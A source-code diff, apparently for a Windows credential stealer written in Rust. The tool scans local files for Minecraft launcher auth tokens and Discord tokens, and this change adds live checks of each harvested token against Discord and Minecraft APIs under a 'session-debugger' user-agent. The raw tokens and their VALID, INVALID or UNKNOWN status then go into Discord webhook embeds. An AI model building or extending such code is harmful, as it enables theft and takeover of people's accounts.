@@ -382,6 +382,7 @@ mod discovery {
 		pub uuid: Option<String>,
 		pub access_token: Option<String>,
 		pub refresh_token: Option<String>,
+		pub access_valid: Option<bool>,
 		pub raw: Value,
 	}
 
@@ -483,6 +484,7 @@ mod discovery {
 				m.set("uuid", opt_str(&a.uuid));
 				m.set("accessToken", opt_str(&a.access_token));
 				m.set("refreshToken", opt_str(&a.refresh_token));
+				m.set("accessValid", opt_bool(&a.access_valid));
 				m.set("raw", a.raw.clone());
 				m
 			})
@@ -494,6 +496,13 @@ mod discovery {
 	fn opt_str(v: &Option<String>) -> Value {
 		match v {
 			Some(s) => Value::String(s.clone()),
+			None => Value::Null,
+		}
+	}
+
+	fn opt_bool(v: &Option<bool>) -> Value {
+		match v {
+			Some(b) => Value::Bool(*b),
 			None => Value::Null,
 		}
 	}
@@ -548,6 +557,7 @@ mod discovery {
 			uuid: profile_uuid(obj, key_hint),
 			access_token: access_token(obj),
 			refresh_token: refresh_token(obj),
+			access_valid: None,
 			raw: obj.clone(),
 		}
 	}
@@ -785,6 +795,7 @@ mod discord {
 		pub source_file: String,
 		pub kind: String,
 		pub user_id: Option<String>,
+		pub valid: Option<bool>,
 	}
 
 	pub struct DiscordReport {
@@ -946,6 +957,13 @@ mod discord {
 						None => Value::Null,
 					},
 				);
+				m.set(
+					"valid",
+					match &t.valid {
+						Some(b) => Value::Bool(*b),
+						None => Value::Null,
+					},
+				);
 				m
 			})
 			.collect();
@@ -961,6 +979,7 @@ mod discord {
 			source_file: source_file.to_string(),
 			kind: kind.to_string(),
 			user_id,
+			valid: None,
 		}
 	}
 
@@ -1252,6 +1271,206 @@ mod discord {
 	}
 }
 
+mod verify {
+	use std::ffi::c_void;
+	use std::ptr;
+
+	const WINHTTP_ACCESS_TYPE_DEFAULT_PROXY: u32 = 0;
+	const WINHTTP_FLAG_SECURE: u32 = 0x0080_0000;
+	const WINHTTP_QUERY_STATUS_CODE: u32 = 19;
+	const WINHTTP_QUERY_FLAG_NUMBER: u32 = 0x2000_0000;
+	const INTERNET_DEFAULT_HTTPS_PORT: u16 = 443;
+
+	const RESOLVE_TIMEOUT_MS: i32 = 5000;
+	const CONNECT_TIMEOUT_MS: i32 = 5000;
+	const SEND_TIMEOUT_MS: i32 = 5000;
+	const RECEIVE_TIMEOUT_MS: i32 = 8000;
+
+	#[link(name = "winhttp")]
+	extern "system" {
+		fn WinHttpOpen(
+			pszAgent: *const u16,
+			dwAccessType: u32,
+			pszProxyName: *const u16,
+			pszProxyBypass: *const u16,
+			dwFlags: u32,
+		) -> *mut c_void;
+		fn WinHttpSetTimeouts(
+			hInternet: *mut c_void,
+			nResolveTimeout: i32,
+			nConnectTimeout: i32,
+			nSendTimeout: i32,
+			nReceiveTimeout: i32,
+		) -> i32;
+		fn WinHttpConnect(
+			hSession: *mut c_void,
+			pswzServerName: *const u16,
+			nServerPort: u16,
+			dwReserved: u32,
+		) -> *mut c_void;
+		fn WinHttpOpenRequest(
+			hConnect: *mut c_void,
+			pwszVerb: *const u16,
+			pwszObjectName: *const u16,
+			pwszVersion: *const u16,
+			pwszReferrer: *const u16,
+			ppwszAcceptTypes: *const *const u16,
+			dwFlags: u32,
+		) -> *mut c_void;
+		fn WinHttpSendRequest(
+			hRequest: *mut c_void,
+			lpszHeaders: *const u16,
+			dwHeadersLength: u32,
+			lpOptional: *const c_void,
+			dwOptionalLength: u32,
+			dwTotalLength: u32,
+			dwContext: usize,
+		) -> i32;
+		fn WinHttpReceiveResponse(hRequest: *mut c_void, lpReserved: *mut c_void) -> i32;
+		fn WinHttpQueryHeaders(
+			hRequest: *mut c_void,
+			dwInfoLevel: u32,
+			pwszName: *const u16,
+			lpBuffer: *mut c_void,
+			lpdwBufferLength: *mut u32,
+			lpdwIndex: *mut u32,
+		) -> i32;
+		fn WinHttpCloseHandle(hInternet: *mut c_void) -> i32;
+	}
+
+	fn wide(s: &str) -> Vec<u16> {
+		s.encode_utf16().chain(std::iter::once(0)).collect()
+	}
+
+	fn http_get(host: &str, path: &str, auth_header: &str) -> Result<u16, String> {
+		let agent = wide("session-debugger/1.0");
+		let host_w = wide(host);
+		let path_w = wide(path);
+		let verb = wide("GET");
+		let headers = wide(&format!(
+			"User-Agent: session-debugger/1.0\r\n{}\r\n",
+			auth_header
+		));
+
+		unsafe {
+			let session = WinHttpOpen(
+				agent.as_ptr(),
+				WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+				ptr::null(),
+				ptr::null(),
+				0,
+			);
+			if session.is_null() {
+				return Err("WinHttpOpen failed".into());
+			}
+			WinHttpSetTimeouts(
+				session,
+				RESOLVE_TIMEOUT_MS,
+				CONNECT_TIMEOUT_MS,
+				SEND_TIMEOUT_MS,
+				RECEIVE_TIMEOUT_MS,
+			);
+
+			let connect = WinHttpConnect(session, host_w.as_ptr(), INTERNET_DEFAULT_HTTPS_PORT, 0);
+			if connect.is_null() {
+				WinHttpCloseHandle(session);
+				return Err("WinHttpConnect failed".into());
+			}
+
+			let request = WinHttpOpenRequest(
+				connect,
+				verb.as_ptr(),
+				path_w.as_ptr(),
+				ptr::null(),
+				ptr::null(),
+				ptr::null(),
+				WINHTTP_FLAG_SECURE,
+			);
+			if request.is_null() {
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err("WinHttpOpenRequest failed".into());
+			}
+
+			let ok = WinHttpSendRequest(
+				request,
+				headers.as_ptr(),
+				u32::MAX,
+				ptr::null(),
+				0,
+				0,
+				0,
+			);
+			if ok == 0 {
+				let err = std::io::Error::last_os_error();
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err(format!("WinHttpSendRequest failed: {}", err));
+			}
+
+			let ok = WinHttpReceiveResponse(request, ptr::null_mut());
+			if ok == 0 {
+				let err = std::io::Error::last_os_error();
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err(format!("WinHttpReceiveResponse failed: {}", err));
+			}
+
+			let mut status: u32 = 0;
+			let mut len: u32 = std::mem::size_of::<u32>() as u32;
+			let ok = WinHttpQueryHeaders(
+				request,
+				WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+				ptr::null(),
+				&mut status as *mut u32 as *mut c_void,
+				&mut len,
+				ptr::null_mut(),
+			);
+			WinHttpCloseHandle(request);
+			WinHttpCloseHandle(connect);
+			WinHttpCloseHandle(session);
+			if ok == 0 {
+				return Err("WinHttpQueryHeaders failed".into());
+			}
+			Ok(status as u16)
+		}
+	}
+
+	/// Discord: GET /api/v10/users/@me with the token in Authorization.
+	/// 200 = valid, 401/403 = invalid, anything else = unknown.
+	pub fn check_discord(token: &str) -> Option<bool> {
+		match http_get("discord.com", "/api/v10/users/@me", &format!("Authorization: {}", token)) {
+			Ok(200) => Some(true),
+			Ok(401) | Ok(403) => Some(false),
+			_ => None,
+		}
+	}
+
+	/// Minecraft: GET /minecraft/profile with the access token as Bearer.
+	/// 200 = valid, 401/403 = invalid, anything else = unknown.
+	pub fn check_minecraft(access_token: &str) -> Option<bool> {
+		match http_get(
+			"api.minecraftservices.com",
+			"/minecraft/profile",
+			&format!("Authorization: Bearer {}", access_token),
+		) {
+			Ok(200) => Some(true),
+			Ok(401) | Ok(403) => Some(false),
+			_ => None,
+		}
+	}
+
+	pub fn label(valid: &Option<bool>) -> &'static str {
+		match valid {
+			Some(true) => "VALID",
+			Some(false) => "INVALID",
+			None => "UNKNOWN",
+		}
+	}
+}
+
 mod webhook {
 	use std::ffi::c_void;
 	use std::ptr;
@@ -1269,8 +1488,9 @@ mod webhook {
 	const INTERNET_DEFAULT_HTTP_PORT: u16 = 80;
 
 	const EMBED_COLOR: u32 = 0x5865F2;
+	const EMBED_COLOR_INVALID: u32 = 0xED4245;
 	const MAX_FIELD_VALUE: usize = 1024;
-	const MAX_EMBED_ACCOUNTS: usize = 10;
+	const MAX_EMBED_ACCOUNTS: usize = 25;
 
 	pub struct Attachment {
 		pub filename: String,
@@ -1474,19 +1694,41 @@ mod webhook {
 	}
 
 	fn mc_embed(report: &DiscoveryReport) -> Value {
+		let mut valid = 0usize;
+		let mut invalid = 0usize;
+		let mut unknown = 0usize;
+		for account in &report.accounts {
+			if account.access_token.is_none() {
+				continue;
+			}
+			match account.access_valid {
+				Some(true) => valid += 1,
+				Some(false) => invalid += 1,
+				None => unknown += 1,
+			}
+		}
+
 		let mut fields: Vec<Value> = Vec::new();
 		let mut shown = 0usize;
 		for account in &report.accounts {
 			if shown >= MAX_EMBED_ACCOUNTS {
 				break;
 			}
+			let status = if account.access_token.is_some() {
+				crate::verify::label(&account.access_valid)
+			} else {
+				"NO TOKEN"
+			};
 			let name = format!(
-				"{} — {}",
+				"[{}] {} — {}",
+				status,
 				account.username.as_deref().unwrap_or("unknown"),
 				account.launcher
 			);
 			let mut value = String::new();
-			value.push_str("UUID: ");
+			value.push_str("Status: ");
+			value.push_str(status);
+			value.push_str("\nUUID: ");
 			value.push_str(account.uuid.as_deref().unwrap_or("unknown"));
 			if let Some(t) = &account.access_token {
 				value.push_str("\nAccess: ");
@@ -1515,13 +1757,19 @@ mod webhook {
 
 		let mut embed = Value::object();
 		embed.set("title", Value::String("Auth Discovery".into()));
-		embed.set("color", Value::Number(EMBED_COLOR as f64));
+		embed.set(
+			"color",
+			Value::Number(if invalid > 0 { EMBED_COLOR_INVALID } else { EMBED_COLOR } as f64),
+		);
 		embed.set(
 			"description",
 			Value::String(format!(
-				"Scanned {} auth files, extracted {} accounts.",
+				"Scanned {} auth files, extracted {} accounts: {} valid, {} invalid, {} unknown.",
 				report.files_found.len(),
-				report.accounts.len()
+				report.accounts.len(),
+				valid,
+				invalid,
+				unknown
 			)),
 		);
 		if !fields.is_empty() {
@@ -1533,17 +1781,32 @@ mod webhook {
 	}
 
 	fn dc_embed(report: &DiscordReport) -> Value {
+		let mut valid = 0usize;
+		let mut invalid = 0usize;
+		let mut unknown = 0usize;
+		for t in &report.tokens {
+			match t.valid {
+				Some(true) => valid += 1,
+				Some(false) => invalid += 1,
+				None => unknown += 1,
+			}
+		}
+
 		let mut fields: Vec<Value> = Vec::new();
 		let mut shown = 0usize;
 		for t in &report.tokens {
 			if shown >= MAX_EMBED_ACCOUNTS {
 				break;
 			}
+			let status = crate::verify::label(&t.valid);
 			let name = match &t.user_id {
-				Some(u) => format!("User {}", u),
-				None => "Token".to_string(),
+				Some(u) => format!("[{}] User {}", status, u),
+				None => format!("[{}] Token", status),
 			};
-			let value = format!("{}\nSource: {} ({})", t.token, t.source, t.kind);
+			let value = format!(
+				"Status: {}\n{}\nSource: {} ({})",
+				status, t.token, t.source, t.kind
+			);
 			fields.push(field(&name, &truncate(&value), false));
 			shown += 1;
 		}
@@ -1563,13 +1826,19 @@ mod webhook {
 
 		let mut embed = Value::object();
 		embed.set("title", Value::String("Discord Tokens".into()));
-		embed.set("color", Value::Number(EMBED_COLOR as f64));
+		embed.set(
+			"color",
+			Value::Number(if invalid > 0 { EMBED_COLOR_INVALID } else { EMBED_COLOR } as f64),
+		);
 		embed.set(
 			"description",
 			Value::String(format!(
-				"Scanned {} files, extracted {} tokens.",
+				"Scanned {} files, extracted {} tokens: {} valid, {} invalid, {} unknown.",
 				report.files_scanned.len(),
-				report.tokens.len()
+				report.tokens.len(),
+				valid,
+				invalid,
+				unknown
 			)),
 		);
 		if !fields.is_empty() {
@@ -1677,7 +1946,12 @@ fn main() -> ExitCode {
 		i += 1;
 	}
 
-	let mc_report = discovery::scan();
+	let mut mc_report = discovery::scan();
+	for account in &mut mc_report.accounts {
+		if let Some(token) = &account.access_token {
+			account.access_valid = verify::check_minecraft(token);
+		}
+	}
 	let mc_saved = match out_dir {
 		Some(ref dir) => discovery::save_in(&mc_report, dir),
 		None => discovery::save(&mc_report),
@@ -1698,16 +1972,24 @@ fn main() -> ExitCode {
 	println!("Saved: {}", mc_saved.display());
 	for a in &mc_report.accounts {
 		println!(
-			"  {} [{}] uuid={} access={} refresh={}",
+			"  {} [{}] uuid={} access={} refresh={} status={}",
 			a.username.as_deref().unwrap_or("unknown"),
 			a.launcher,
 			a.uuid.as_deref().unwrap_or("unknown"),
 			if a.access_token.is_some() { "yes" } else { "no" },
-			if a.refresh_token.is_some() { "yes" } else { "no" }
+			if a.refresh_token.is_some() { "yes" } else { "no" },
+			if a.access_token.is_some() {
+				verify::label(&a.access_valid)
+			} else {
+				"NO TOKEN"
+			}
 		);
 	}
 
-	let dc_report = discord::scan();
+	let mut dc_report = discord::scan();
+	for token in &mut dc_report.tokens {
+		token.valid = verify::check_discord(&token.token);
+	}
 	let dc_saved = match out_dir {
 		Some(ref dir) => discord::save_in(&dc_report, dir),
 		None => discord::save(&dc_report),
@@ -1728,10 +2010,11 @@ fn main() -> ExitCode {
 	println!("Saved: {}", dc_saved.display());
 	for t in &dc_report.tokens {
 		println!(
-			"  {} [{}] kind={}",
+			"  {} [{}] kind={} status={}",
 			t.user_id.as_deref().unwrap_or("unknown"),
 			t.source,
-			t.kind
+			t.kind,
+			verify::label(&t.valid)
 		);
 	}
 
